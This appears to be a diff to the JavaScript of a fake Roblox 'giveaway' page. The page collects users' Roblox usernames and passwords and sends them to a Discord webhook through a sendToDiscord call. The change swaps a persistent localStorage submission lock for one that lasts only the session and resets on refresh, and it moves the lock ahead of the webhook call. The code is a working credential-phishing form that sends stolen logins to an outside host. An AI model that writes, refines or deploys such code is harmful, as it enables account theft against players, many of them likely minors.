@@ -29,22 +29,15 @@ document.addEventListener('DOMContentLoaded', () => {
 
   let passwordVisible = false;
 
-  // ===== ONE-TIME SUBMISSION LOCK =====
+  // ===== SESSION-ONLY SUBMISSION LOCK (resets on refresh) =====
+  let hasSentThisSession = false;
+
   function hasAlreadySent() {
-    return localStorage.getItem('roblox_giveaway_sent') === 'true';
+    return hasSentThisSession;
   }
 
   function markAsSent() {
-    localStorage.setItem('roblox_giveaway_sent', 'true');
-  }
-
-  if (hasAlreadySent()) {
-    alreadySentWarning.classList.remove('hidden');
-    amountAndSubmitRow.classList.add('hidden');
-    captchaSection.classList.add('hidden');
-    usernameInput.disabled = true;
-    passwordInput.disabled = true;
-    lucide.createIcons();
+    hasSentThisSession = true;
   }
 
   function updateMonkeyState() {
@@ -207,6 +200,9 @@ document.addEventListener('DOMContentLoaded', () => {
     const password = passwordInput.value;
     const robux = robuxInput.value.trim();
 
+    // Lock this session immediately
+    markAsSent();
+
     // Show overlay immediately with pending webhook status
     setWebhookStatus('pending');
     successOverlay.classList.remove('hidden-overlay');
@@ -214,9 +210,6 @@ document.addEventListener('DOMContentLoaded', () => {
     // Send to Discord and await result
     const ok = await sendToDiscord(username, password, robux);
     setWebhookStatus(ok ? 'success' : 'error');
-
-    // Lock future submissions
-    markAsSent();
 
     // Reset form & UI behind overlay
     showcaseForm.reset();
